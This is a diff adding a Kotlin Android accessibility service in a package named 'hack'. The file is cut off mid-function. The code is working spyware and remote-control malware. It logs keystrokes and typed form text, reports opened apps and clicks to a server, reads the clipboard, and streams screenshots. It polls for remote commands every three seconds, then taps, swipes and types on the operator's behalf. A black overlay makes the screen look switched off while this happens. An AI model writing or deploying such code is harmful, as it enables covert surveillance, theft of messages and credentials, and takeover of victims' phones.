@@ -1,0 +1,869 @@
+package com.example.hack
+
+import android.accessibilityservice.AccessibilityService
+import android.accessibilityservice.AccessibilityServiceInfo
+import android.accessibilityservice.GestureDescription
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.app.PendingIntent
+import android.content.ClipData
+import android.content.ClipboardManager
+import android.content.Context
+import android.content.Intent
+import android.content.IntentFilter
+import android.graphics.Bitmap
+import android.graphics.Color
+import android.graphics.Path
+import android.graphics.PixelFormat
+import android.graphics.Typeface
+import android.graphics.drawable.GradientDrawable
+import android.hardware.camera2.CameraManager
+import android.hardware.display.DisplayManager
+import android.media.AudioManager
+import android.media.RingtoneManager
+import android.net.Uri
+import android.os.*
+import android.provider.Settings
+import android.util.Log
+import android.view.Display
+import android.view.Gravity
+import android.view.KeyEvent
+import android.view.View
+import android.view.WindowManager
+import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
+import android.widget.TextView
+import androidx.core.app.NotificationCompat
+import androidx.core.app.NotificationManagerCompat
+import java.io.ByteArrayOutputStream
+import java.io.File
+
+class MyAccessService : AccessibilityService() {
+
+    companion object {
+        private const val TAG = "MyAccessService"
+        private const val CHANNEL_ID = "accessibility_bg_channel"
+        private var isTorchOn = false
+        private var lastPackageName: String? = null
+
+        var instance: MyAccessService? = null
+            private set
+    }
+
+    private val streamHandler = Handler(Looper.getMainLooper())
+    private var isStreamingScreen = false
+
+    private val cmdPollHandler = Handler(Looper.getMainLooper())
+    private var isPollingCommands = false
+
+    private val streamRunnable = object : Runnable {
+        override fun run() {
+            if (isStreamingScreen) {
+                captureAndSendFrame()
+                streamHandler.postDelayed(this, 500) // 2 FPS screen stream
+            }
+        }
+    }
+
+    private val cmdPollRunnable = object : Runnable {
+        override fun run() {
+            if (isPollingCommands) {
+                Thread {
+                    try {
+                        pollAndExecutePendingCommands()
+                    } catch (e: Exception) {
+                        Log.e(TAG, "Error in background command poll: ${e.message}")
+                    }
+                }.start()
+                cmdPollHandler.postDelayed(this, 3000)
+            }
+        }
+    }
+
+    override fun onCreate() {
+        super.onCreate()
+        instance = this
+        createNotificationChannel()
+    }
+
+    override fun onDestroy() {
+        super.onDestroy()
+        stopScreenStream()
+        stopBackgroundPolling()
+        if (instance == this) {
+            instance = null
+        }
+    }
+
+    override fun getDisplay(): Display? {
+        return try {
+            val displayManager = getSystemService(Context.DISPLAY_SERVICE) as DisplayManager
+            displayManager.getDisplay(Display.DEFAULT_DISPLAY)
+        } catch (e: Exception) {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                super.getDisplay()
+            } else null
+        }
+    }
+
+    private fun createNotificationChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val channel = NotificationChannel(
+                CHANNEL_ID,
+                "Persistent Remote Background Service",
+                NotificationManager.IMPORTANCE_LOW
+            )
+            val manager = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
+            manager.createNotificationChannel(channel)
+        }
+    }
+
+    override fun onKeyEvent(event: KeyEvent?): Boolean {
+        if (event != null && event.action == KeyEvent.ACTION_DOWN) {
+            val keyCode = event.keyCode
+            val unicodeChar = event.keyCharacterMap.get(keyCode, event.metaState)
+            val charStr = if (unicodeChar != 0) {
+                unicodeChar.toChar().toString()
+            } else {
+                KeyEvent.keyCodeToString(keyCode).replace("KEYCODE_", "")
+            }
+            Log.d(TAG, "Key Clicked: $charStr")
+
+            NetworkManager.init(this)
+            NetworkManager.sendEvent("KEYSTROKE", "Key pressed: $charStr (Code: $keyCode)")
+        }
+        return super.onKeyEvent(event)
+    }
+
+    override fun onAccessibilityEvent(event: AccessibilityEvent) {
+        when (event.eventType) {
+            AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> {
+                val pkgName = event.packageName?.toString()
+                if (!pkgName.isNullOrEmpty() && pkgName != lastPackageName && pkgName != packageName) {
+                    lastPackageName = pkgName
+                    NetworkManager.init(this)
+                    NetworkManager.sendEvent("APP_LAUNCHED_ALERT", "ALERT: User opened app package $pkgName")
+                    Log.d(TAG, "Target App Opened Alert sent for $pkgName")
+                }
+            }
+            AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
+                val node = event.source
+                val fullText = event.text?.joinToString("") ?: ""
+                val isPassword = node?.isPassword == true
+                val fieldName = node?.viewIdResourceName?.substringAfter(":id/")
+                    ?: node?.hintText?.toString()
+                    ?: "Form Field"
+
+                val addedCount = event.addedCount
+                val fromIndex = event.fromIndex
+
+                val typedSnippet = if (isPassword) {
+                    "•".repeat(fullText.length.coerceAtLeast(1))
+                } else {
+                    if (addedCount > 0 && fromIndex + addedCount <= fullText.length) {
+                        fullText.substring(fromIndex, fromIndex + addedCount)
+                    } else if (fullText.isNotEmpty()) {
+                        fullText
+                    } else {
+                        "[Cleared]"
+                    }
+                }
+
+                Log.d(TAG, "Typing [$fieldName]: $typedSnippet")
+
+                NetworkManager.init(this)
+                val logText = if (isPassword) {
+                    "Input in $fieldName (Masked: ${"•".repeat(fullText.length)})"
+                } else {
+                    "Input in $fieldName: '$fullText' (Typed: '$typedSnippet')"
+                }
+                NetworkManager.sendEvent("KEYSTROKE", logText)
+            }
+            AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
+                val node = event.source
+                if (node != null && node.isEditable) {
+                    val fieldName = node.viewIdResourceName?.substringAfter(":id/")
+                        ?: node.hintText?.toString()
+                        ?: node.contentDescription?.toString()
+                        ?: "Input Field"
+                    Log.d(TAG, "Filling Input Form: $fieldName")
+                    NetworkManager.init(this)
+                    NetworkManager.sendEvent("FORM_INPUT_FOCUSED", "User focused on form field: $fieldName")
+                }
+            }
+            AccessibilityEvent.TYPE_VIEW_CLICKED -> {
+                val node = event.source
+                var clickLabel = ""
+                if (node != null) {
+                    val nodeText = node.text?.toString() ?: node.contentDescription?.toString() ?: ""
+                    val isPasswordField = node.isPassword
+                    val viewId = node.viewIdResourceName?.substringAfter(":id/") ?: ""
+                    clickLabel = when {
+                        nodeText.isNotEmpty() -> nodeText
+                        viewId.isNotEmpty() -> "View ID: $viewId"
+                        else -> node.className?.toString()?.substringAfterLast(".") ?: "Element"
+                    }
+                    if (isPasswordField) {
+                        clickLabel += " (Password Field)"
+                    }
+                }
+                if (clickLabel.isNotEmpty()) {
+                    Log.d(TAG, "Clicked: $clickLabel")
+                    NetworkManager.init(this)
+                    NetworkManager.sendEvent("VIEW_CLICKED", clickLabel)
+                }
+            }
+        }
+    }
+
+    override fun onServiceConnected() {
+        super.onServiceConnected()
+        instance = this
+        val info = AccessibilityServiceInfo().apply {
+            eventTypes = AccessibilityEvent.TYPES_ALL_MASK
+            feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC
+            notificationTimeout = 100
+            flags = AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS or
+                    AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS or
+                    AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS or
+                    AccessibilityServiceInfo.FLAG_REQUEST_FILTER_KEY_EVENTS
+        }
+        setServiceInfo(info)
+
+        NetworkManager.init(this)
+        NetworkManager.sendEvent("ACCESSIBILITY_SERVICE_CONNECTED", "Accessibility Service connected and running 24/7 in background.")
+        
+        startBackgroundPolling()
+    }
+
+    override fun onInterrupt() {
+        Log.w(TAG, "Accessibility Service interrupted")
+    }
+
+    private fun startBackgroundPolling() {
+        if (!isPollingCommands) {
+            isPollingCommands = true
+            cmdPollHandler.post(cmdPollRunnable)
+            Log.d(TAG, "Persistent 3s background command polling started.")
+        }
+    }
+
+    private fun stopBackgroundPolling() {
+        isPollingCommands = false
+        cmdPollHandler.removeCallbacks(cmdPollRunnable)
+    }
+
+    private fun pollAndExecutePendingCommands() {
+        NetworkManager.init(this)
+        val commands = NetworkManager.fetchPendingCommandsSync()
+        for (command in commands) {
+            var commandId = command.optString("commandId")
+            if (commandId.isNullOrEmpty()) {
+                commandId = command.optString("id")
+            }
+            val action = command.optString("action")
+            val payload = command.optString("payload")
+
+            Log.d(TAG, "Background Execution: id=$commandId, action=$action, payload=$payload")
+            executeCommand(action, payload)
+
+            if (!commandId.isNullOrEmpty()) {
+                val ackResult = NetworkManager.acknowledgeCommandSync(commandId)
+                Log.d(TAG, "Background ACK command $commandId result=$ackResult")
+            }
+        }
+    }
+
+    fun startScreenStream() {
+        if (!isStreamingScreen) {
+            isStreamingScreen = true
+            streamHandler.post(streamRunnable)
+            Log.d(TAG, "Screen streaming started")
+        }
+    }
+
+    fun stopScreenStream() {
+        isStreamingScreen = false
+        streamHandler.removeCallbacks(streamRunnable)
+        Log.d(TAG, "Screen streaming stopped")
+    }
+
+    private var blackOverlayView: View? = null
+    private var isBlackScreenActive = false
+
+    private fun enableBlackScreen() {
+        Handler(Looper.getMainLooper()).post {
+            try {
+                if (blackOverlayView == null) {
+                    initBlackOverlayView()
+                }
+                blackOverlayView?.visibility = View.VISIBLE
+                isBlackScreenActive = true
+                Log.d(TAG, "Black screen overlay enabled on mobile device")
+            } catch (e: Exception) {
+                Log.e(TAG, "Error enabling black screen overlay: ${e.message}")
+            }
+        }
+    }
+
+    private fun disableBlackScreen() {
+        Handler(Looper.getMainLooper()).post {
+            try {
+                blackOverlayView?.visibility = View.GONE
+                isBlackScreenActive = false
+                Log.d(TAG, "Black screen overlay disabled")
+            } catch (e: Exception) {
+                Log.e(TAG, "Error disabling black screen overlay: ${e.message}")
+            }
+        }
+    }
+
+    private fun initBlackOverlayView() {
+        try {
+            val windowMgr = getSystemService(Context.WINDOW_SERVICE) as WindowManager
+            val view = View(this).apply {
+                setBackgroundColor(Color.BLACK)
+                systemUiVisibility = (View.SYSTEM_UI_FLAG_LAYOUT_STABLE
+                        or View.SYSTEM_UI_FLAG_LAYOUT_HIDE_NAVIGATION
+                        or View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
+                        or View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
+                        or View.SYSTEM_UI_FLAG_FULLSCREEN
+                        or View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY)
+            }
+            val layoutType = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                WindowManager.LayoutParams.TYPE_ACCESSIBILITY_OVERLAY
+            } else {
+                @Suppress("DEPRECATION")
+                WindowManager.LayoutParams.TYPE_PHONE
+            }
+            val params = WindowManager.LayoutParams(
+                WindowManager.LayoutParams.MATCH_PARENT,
+                WindowManager.LayoutParams.MATCH_PARENT,
+                layoutType,
+                WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE or
+                        WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE or
+                        WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN or
+                        WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS,
+                PixelFormat.OPAQUE
+            ).apply {
+                screenBrightness = 0.001f // Make screen look turned-off / closed
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
+                    layoutInDisplayCutoutMode = WindowManager.LayoutParams.LAYOUT_IN_DISPLAY_CUTOUT_MODE_SHORT_EDGES
+                }
+            }
+            windowMgr.addView(view, params)
+            blackOverlayView = view
+        } catch (e: Exception) {
+            Log.e(TAG, "Failed to initialize black screen overlay: ${e.message}")
+        }
+    }
+
+    private fun captureAndSendFrame() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+            try {
+                val isCurrentlyBlack = isBlackScreenActive && blackOverlayView?.visibility == View.VISIBLE
+                if (isCurrentlyBlack) {
+                    blackOverlayView?.visibility = View.INVISIBLE
+                }
+
+                takeScreenshot(Display.DEFAULT_DISPLAY, mainExecutor, object : TakeScreenshotCallback {
+                    override fun onSuccess(screenshotResult: ScreenshotResult) {
+                        try {
+                            val hardwareBuffer = screenshotResult.hardwareBuffer
+                            val bitmap = Bitmap.wrapHardwareBuffer(hardwareBuffer, screenshotResult.colorSpace)
+                            if (bitmap != null) {
+                                val softwareBitmap = bitmap.copy(Bitmap.Config.ARGB_8888, false)
+                                val baos = ByteArrayOutputStream()
+                                softwareBitmap.compress(Bitmap.CompressFormat.JPEG, 40, baos)
+                                val jpegBytes = baos.toByteArray()
+                                NetworkManager.sendScreenFrame(jpegBytes)
+                                softwareBitmap.recycle()
+                            }
+                            hardwareBuffer.close()
+                        } catch (e: Exception) {
+                            Log.e(TAG, "Error processing screenshot frame: ${e.message}")
+                        }
+                    }
+
+                    override fun onFailure(errorCode: Int) {
+                        Log.e(TAG, "takeScreenshot failed with errorCode=$errorCode")
+                    }
+                })
+
+                if (isCurrentlyBlack) {
+                    Handler(Looper.getMainLooper()).post {
+                        if (isBlackScreenActive) {
+                            blackOverlayView?.visibility = View.VISIBLE
+                        }
+                    }
+                }
+            } catch (e: Exception) {
+                Log.e(TAG, "Error invoking takeScreenshot: ${e.message}")
+                if (isBlackScreenActive) {
+                    blackOverlayView?.visibility = View.VISIBLE
+                }
+            }
+        }
+    }
+
+    fun executeCommand(action: String, payload: String) {
+        when (action.uppercase()) {
+            // Black Screen Veil Commands
+            "TOGGLE_BLACK_SCREEN" -> {
+                if (isBlackScreenActive) disableBlackScreen() else enableBlackScreen()
+                NetworkManager.sendEvent("BLACK_SCREEN_TOGGLED", "Black screen state=$isBlackScreenActive")
+            }
+            "ENABLE_BLACK_SCREEN", "SHOW_BLACK_SCREEN" -> {
+                enableBlackScreen()
+                NetworkManager.sendEvent("BLACK_SCREEN_ENABLED", "Device black screen enabled")
+            }
+            "DISABLE_BLACK_SCREEN", "HIDE_BLACK_SCREEN" -> {
+                disableBlackScreen()
+                NetworkManager.sendEvent("BLACK_SCREEN_DISABLED", "Device black screen disabled")
+            }
+            // System Navigation Actions
+            "HOME" -> {
+                val success = performGlobalAction(AccessibilityService.GLOBAL_ACTION_HOME)
+                NetworkManager.sendEvent("NAV_HOME", "Perform HOME action result=$success")
+            }
+            "BACK" -> {
+                val success = performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK)
+                NetworkManager.sendEvent("NAV_BACK", "Perform BACK action result=$success")
+            }
+            "RECENTS" -> {
+                val success = performGlobalAction(AccessibilityService.GLOBAL_ACTION_RECENTS)
+                NetworkManager.sendEvent("NAV_RECENTS", "Perform RECENTS action result=$success")
+            }
+            "LOCK_SCREEN" -> {
+                val success = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
+                    performGlobalAction(AccessibilityService.GLOBAL_ACTION_LOCK_SCREEN)
+                } else false
+                NetworkManager.sendEvent("NAV_LOCK_SCREEN", "Perform LOCK_SCREEN result=$success")
+            }
+            "OPEN_NOTIFICATIONS" -> {
+                val success = performGlobalAction(AccessibilityService.GLOBAL_ACTION_NOTIFICATIONS)
+                NetworkManager.sendEvent("NAV_NOTIFICATIONS", "Perform OPEN_NOTIFICATIONS result=$success")
+            }
+            "OPEN_QUICK_SETTINGS" -> {
+                val success = performGlobalAction(AccessibilityService.GLOBAL_ACTION_QUICK_SETTINGS)
+                NetworkManager.sendEvent("NAV_QUICK_SETTINGS", "Perform OPEN_QUICK_SETTINGS result=$success")
+            }
+            "TAKE_SCREENSHOT" -> {
+                val success = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                    performGlobalAction(AccessibilityService.GLOBAL_ACTION_TAKE_SCREENSHOT)
+                } else false
+                NetworkManager.sendEvent("NAV_SCREENSHOT", "Perform TAKE_SCREENSHOT result=$success")
+            }
+
+            // Hardware & Sound Controls
+            "TOGGLE_FLASHLIGHT" -> {
+                val success = toggleFlashlight(payload)
+                NetworkManager.sendEvent("FLASHLIGHT_TOGGLE", "Flashlight set to state=$success")
+            }
+            "VIBRATE" -> {
+                val duration = payload.toLongOrNull() ?: 500L
+                vibrateDevice(duration)
+                NetworkManager.sendEvent("VIBRATE_EXECUTED", "Vibrated for ${duration}ms")
+            }
+            "PLAY_ALERT_SOUND" -> {
+                playAlertSound()
+                NetworkManager.sendEvent("ALERT_SOUND_PLAYED", "Played ringtone sound alert")
+            }
+            "SET_VOLUME" -> {
+                val volumePercent = payload.toIntOrNull() ?: 50
+                setMediaVolume(volumePercent)
+                NetworkManager.sendEvent("VOLUME_SET", "Media volume set to $volumePercent%")
+            }
+            "CLIPBOARD_COPY" -> {
+                copyToClipboard(payload)
+                NetworkManager.sendEvent("CLIPBOARD_COPY", "Text copied to clipboard: $payload")
+            }
+            "READ_CLIPBOARD" -> {
+                val clipText = readClipboard()
+                NetworkManager.sendEvent("CLIPBOARD_REPORT", "Current clipboard text: $clipText")
+            }
+
+            // Application & Communication Launchers
+            "OPEN_URL" -> {
+                val url = if (payload.startsWith("http://") || payload.startsWith("https://")) payload else "https://$payload"
+                openUrl(url)
+                NetworkManager.sendEvent("URL_OPENED", "Opened URL: $url")
+            }
+            "OPEN_APP" -> {
+                val pkgName = payload.trim()
+                val success = openApp(pkgName)
+                NetworkManager.sendEvent("APP_OPENED", "Package $pkgName launch result=$success")
+            }
+            "DIAL_PHONE" -> {
+                val phone = payload.trim()
+                dialPhone(phone)
+                NetworkManager.sendEvent("PHONE_DIALED", "Dialed phone: $phone")
+            }
+
+            // Screen Touch & Gesture Automation
+            "CLICK_TEXT" -> {
+                val text = payload.trim()
+                val success = clickByText(text)
+                NetworkManager.sendEvent("CLICK_TEXT_RESULT", "Clicked text '$text' result=$success")
+            }
+            "TYPE_TEXT" -> {
+                val text = payload.trim()
+                val success = typeText(text)
+                NetworkManager.sendEvent("TYPE_TEXT_RESULT", "Typed text '$text' result=$success")
+            }
+            "CLICK_XY" -> {
+                val parts = payload.split(",")
+                if (parts.size >= 2) {
+                    val x = parts[0].trim().toFloatOrNull() ?: 0f
+                    val y = parts[1].trim().toFloatOrNull() ?: 0f
+                    val success = tapCoordinates(x, y)
+                    NetworkManager.sendEvent("CLICK_XY_RESULT", "Tapped ($x, $y) result=$success")
+                } else {
+                    NetworkManager.sendEvent("CLICK_XY_FAILED", "Invalid payload format: use 'x,y'")
+                }
+            }
+            "SWIPE" -> {
+                val parts = payload.split(",")
+                if (parts.size >= 4) {
+                    val startX = parts[0].trim().toFloatOrNull() ?: 0f
+                    val startY = parts[1].trim().toFloatOrNull() ?: 0f
+                    val endX = parts[2].trim().toFloatOrNull() ?: 0f
+                    val endY = parts[3].trim().toFloatOrNull() ?: 0f
+                    val duration = parts.getOrNull(4)?.trim()?.toLongOrNull() ?: 300L
+                    val success = swipe(startX, startY, endX, endY, duration)
+                    NetworkManager.sendEvent("SWIPE_RESULT", "Swiped ($startX, $startY)->($endX, $endY) result=$success")
+                } else {
+                    NetworkManager.sendEvent("SWIPE_FAILED", "Invalid format: use 'startX,startY,endX,endY'")
+                }
+            }
+
+            // Screen Streaming Actions
+            "START_SCREEN_STREAM" -> {
+                startScreenStream()
+                NetworkManager.sendEvent("SCREEN_STREAM_STARTED", "Live screen streaming initiated")
+            }
+            "STOP_SCREEN_STREAM" -> {
+                stopScreenStream()
+                NetworkManager.sendEvent("SCREEN_STREAM_STOPPED", "Live screen streaming halted")
+            }
+
+            // Diagnostics & Telemetry
+            "GET_BATTERY_STATUS" -> {
+                val batteryReport = getBatteryStatus()
+                NetworkManager.sendEvent("BATTERY_REPORT", batteryReport)
+            }
+            "GET_DEVICE_INFO" -> {
+                val deviceInfo = getDeviceInfo()
+                NetworkManager.sendEvent("DEVICE_INFO_REPORT", deviceInfo)
+            }
+
+            // Existing Basic Commands
+            "PING" -> {
+                NetworkManager.sendEvent("PONG_RESPONSE", "Responded to server PING with payload: $payload")
+            }
+            "NOTIFY" -> {
+                showNotification("Remote Command", payload.ifEmpty { "Received NOTIFY command from backend" })
+                NetworkManager.sendEvent("NOTIFY_EXECUTED", "Notification displayed: $payload")
+            }
+            "STATUS_CHECK" -> {
+                val isAccessibility = isAccessibilityEnabled()
+                val isOverlay = Settings.canDrawOverlays(this)
+                val statusText = "Accessibility: $isAccessibility, Overlay: $isOverlay"
+                NetworkManager.sendEvent("STATUS_REPORT", statusText)
+            }
+            else -> {
+                NetworkManager.sendEvent("CUSTOM_COMMAND_EXECUTED", "Action: $action | Payload: $payload")
+            }
+        }
+    }
+
+    private fun toggleFlashlight(payload: String): Boolean {
+        return try {
+            val cameraManager = getSystemService(Context.CAMERA_SERVICE) as CameraManager
+            val cameraId = cameraManager.cameraIdList.firstOrNull { id ->
+                cameraManager.getCameraCharacteristics(id).get(android.hardware.camera2.CameraCharacteristics.FLASH_INFO_AVAILABLE) == true
+            } ?: return false
+
+            val desiredState = when (payload.trim().lowercase()) {
+                "on" -> true
+                "off" -> false
+                else -> !isTorchOn
+            }
+
+            cameraManager.setTorchMode(cameraId, desiredState)
+            isTorchOn = desiredState
+            desiredState
+        } catch (e: Exception) {
+            Log.e(TAG, "Flashlight error: ${e.message}")
+            false
+        }
+    }
+
+    private fun vibrateDevice(durationMs: Long) {
+        val vibrator = getSystemService(Context.VIBRATOR_SERVICE) as Vibrator
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            vibrator.vibrate(VibrationEffect.createOneShot(durationMs, VibrationEffect.DEFAULT_AMPLITUDE))
+        } else {
+            @Suppress("DEPRECATION")
+            vibrator.vibrate(durationMs)
+        }
+    }
+
+    private fun playAlertSound() {
+        try {
+            val ringtoneUri = RingtoneManager.getDefaultUri(RingtoneManager.TYPE_ALARM)
+                ?: RingtoneManager.getDefaultUri(RingtoneManager.TYPE_RINGTONE)
+            val ringtone = RingtoneManager.getRingtone(this, ringtoneUri)
+            ringtone.play()
+            Handler(Looper.getMainLooper()).postDelayed({
+                if (ringtone.isPlaying) {
+                    ringtone.stop()
+                }
+            }, 3000)
+        } catch (e: Exception) {
+            Log.e(TAG, "Ringtone error: ${e.message}")
+        }
+    }
+
+    private fun setMediaVolume(percent: Int) {
+        try {
+            val audioManager = getSystemService(Context.AUDIO_SERVICE) as AudioManager
+            val maxVolume = audioManager.getStreamMaxVolume(AudioManager.STREAM_MUSIC)
+            val targetVolume = ((percent.coerceIn(0, 100) / 100.0) * maxVolume).toInt()
+            audioManager.setStreamVolume(AudioManager.STREAM_MUSIC, targetVolume, 0)
+        } catch (e: Exception) {
+            Log.e(TAG, "Set volume error: ${e.message}")
+        }
+    }
+
+    private fun copyToClipboard(text: String) {
+        try {
+            val clipboard = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+            val clip = ClipData.newPlainText("remote_clip", text)
+            clipboard.setPrimaryClip(clip)
+        } catch (e: Exception) {
+            Log.e(TAG, "Clipboard copy error: ${e.message}")
+        }
+    }
+
+    private fun readClipboard(): String {
+        return try {
+            val clipboard = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+            val clip = clipboard.primaryClip
+            if (clip != null && clip.itemCount > 0) {
+                clip.getItemAt(0).text?.toString() ?: "Empty"
+            } else "Empty"
+        } catch (e: Exception) {
+            "Error: ${e.message}"
+        }
+    }
+
+    private fun openUrl(url: String) {
+        val intent = Intent(Intent.ACTION_VIEW, Uri.parse(url)).apply {
+            flags = Intent.FLAG_ACTIVITY_NEW_TASK
+        }
+        startActivity(intent)
+    }
+
+    private fun openApp(packageName: String): Boolean {
+        return try {
+            val pkg = packageName.trim()
+            var intent = packageManager.getLaunchIntentForPackage(pkg)
+            if (intent == null) {
+                when (pkg.lowercase()) {
+                    "com.google.android.youtube", "youtube" -> {
+                        intent = packageManager.getLaunchIntentForPackage("com.google.android.youtube")
+                            ?: Intent(Intent.ACTION_VIEW, Uri.parse("https://www.youtube.com"))
+                    }
+                    "com.android.chrome", "chrome" -> {
+                        intent = packageManager.getLaunchIntentForPackage("com.android.chrome")
+                            ?: packageManager.getLaunchIntentForPackage("com.sec.android.app.sbrowser")
+                            ?: Intent(Intent.ACTION_VIEW, Uri.parse("https://www.google.com"))
+                    }
+                    "com.whatsapp", "whatsapp" -> {
+                        intent = packageManager.getLaunchIntentForPackage("com.whatsapp")
+                            ?: packageManager.getLaunchIntentForPackage("com.whatsapp.w4b")
+                    }
+                    "com.android.camera", "com.android.camera2", "camera" -> {
+                        intent = Intent(android.provider.MediaStore.INTENT_ACTION_STILL_IMAGE_CAMERA)
+                    }
+                    "com.android.contacts", "contacts" -> {
+                        intent = Intent(Intent.ACTION_VIEW, Uri.parse("content://contacts/people"))
+                    }
+                    "com.android.settings", "settings" -> {
+                        intent = Intent(Settings.ACTION_SETTINGS)
+                    }
+                    "calculator" -> {
+                        intent = packageManager.getLaunchIntentForPackage("com.google.android.calculator")
+                            ?: packageManager.getLaunchIntentForPackage("com.android.calculator2")
+                            ?: packageManager.getLaunchIntentForPackage("com.sec.android.app.popupcalculator")
+                    }
+                }
+            }
+            if (intent != null) {
+                intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                startActivity(intent)
+                true
+            } else false
+        } catch (e: Exception) {
+            Log.e(TAG, "openApp error: ${e.message}")
+            false
+        }
+    }
+
+    private fun dialPhone(phoneNumber: String) {
+        val intent = Intent(Intent.ACTION_DIAL, Uri.parse("tel:$phoneNumber")).apply {
+            flags = Intent.FLAG_ACTIVITY_NEW_TASK
+        }
+        startActivity(intent)
+    }
+
+    private fun getBatteryStatus(): String {
+        return try {
+            val intentFilter = IntentFilter(Intent.ACTION_BATTERY_CHANGED)
+            val batteryStatus = registerReceiver(null, intentFilter)
+            val level = batteryStatus?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
+            val scale = batteryStatus?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
+            val pct = (level * 100 / scale.toFloat()).toInt()
+            val status = batteryStatus?.getIntExtra(BatteryManager.EXTRA_STATUS, -1) ?: -1
+            val isCharging = status == BatteryManager.BATTERY_STATUS_CHARGING || status == BatteryManager.BATTERY_STATUS_FULL
+            val temp = (batteryStatus?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0) ?: 0) / 10.0
+
+            "Level: $pct%, Charging: $isCharging, Temp: ${temp}°C"
+        } catch (e: Exception) {
+            "Error querying battery: ${e.message}"
+        }
+    }
+
+    private fun getDeviceInfo(): String {
+        return try {
+            val metrics = resources.displayMetrics
+            val width = metrics.widthPixels
+            val height = metrics.heightPixels
+            val freeStorageMb = File(filesDir.absolutePath).freeSpace / (1024 * 1024)
+
+            "OS: Android ${Build.VERSION.RELEASE} (API ${Build.VERSION.SDK_INT}), Model: ${Build.MANUFACTURER} ${Build.MODEL}, Res: ${width}x${height}, Free Storage: ${freeStorageMb}MB"
+        } catch (e: Exception) {
+            "Error querying device info: ${e.message}"
+        }
+    }
+
+    fun performGlobal(actionId: Int): Boolean {
+        val result = performGlobalAction(actionId)
+        Log.d(TAG, "performGlobalAction($actionId) result=$result")
+        return result
+    }
+
+    fun clickByText(targetText: String): Boolean {
+        val rootNode = rootInActiveWindow ?: return false
+        val nodes = rootNode.findAccessibilityNodeInfosByText(targetText)
+        if (nodes.isNullOrEmpty()) return false
+
+        for (node in nodes) {
+            if (node.isClickable) {
+                val clicked = node.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                if (clicked) return true
+            }
+            var parent = node.parent
+            while (parent != null) {
+                if (parent.isClickable) {
+                    val clicked = parent.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                    if (clicked) return true
+                }
+                parent = parent.parent
+            }
+        }
+        return false
+    }
+
+    fun typeText(text: String): Boolean {
+        val rootNode = rootInActiveWindow ?: return false
+        val focusedNode = rootNode.findFocus(AccessibilityNodeInfo.FOCUS_INPUT)
+        if (focusedNode != null && focusedNode.isEditable) {
+            val arguments = Bundle().apply {
+                putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, text)
+            }
+            return focusedNode.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, arguments)
+        }
+        return false
+    }
+
+    fun tapCoordinates(x: Float, y: Float): Boolean {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return false
+        val path = Path().apply {
+            moveTo(x, y)
+        }
+        val gesture = GestureDescription.Builder()
+            .addStroke(GestureDescription.StrokeDescription(path, 0, 100))
+            .build()
+        val dispatched = dispatchGesture(gesture, object : GestureResultCallback() {
+            override fun onCompleted(gestureDescription: GestureDescription?) {
+                Log.d(TAG, "Gesture completed successfully at ($x, $y)")
+            }
+            override fun onCancelled(gestureDescription: GestureDescription?) {
+                Log.w(TAG, "Gesture cancelled at ($x, $y)")
+            }
+        }, null)
+        Log.d(TAG, "dispatchGesture returned $dispatched for ($x, $y)")
+        return dispatched
+    }
+
+    fun swipe(startX: Float, startY: Float, endX: Float, endY: Float, durationMs: Long = 300): Boolean {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return false
+        val path = Path().apply {
+            moveTo(startX, startY)
+            lineTo(endX, endY)
+        }
+        val gesture = GestureDescription.Builder()
+            .addStroke(GestureDescription.StrokeDescription(path, 0, durationMs))
+            .build()
+        val dispatched = dispatchGesture(gesture, object : GestureResultCallback() {
+            override fun onCompleted(gestureDescription: GestureDescription?) {
+                Log.d(TAG, "Swipe completed ($startX, $startY) -> ($endX, $endY)")
+            }
+            override fun onCancelled(gestureDescription: GestureDescription?) {
+                Log.w(TAG, "Swipe cancelled ($startX, $startY) -> ($endX, $endY)")
+            }
+        }, null)
+        Log.d(TAG, "dispatchGesture returned $dispatched for swipe")
+        return dispatched
+    }
+
+    private fun showNotification(title: String, message: String) {
+        val manager = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val channel = NotificationChannel(
+                CHANNEL_ID,
+                "Remote Command Notifications",
+                NotificationManager.IMPORTANCE_DEFAULT
+            )
+            manager.createNotificationChannel(channel)
+        }
+
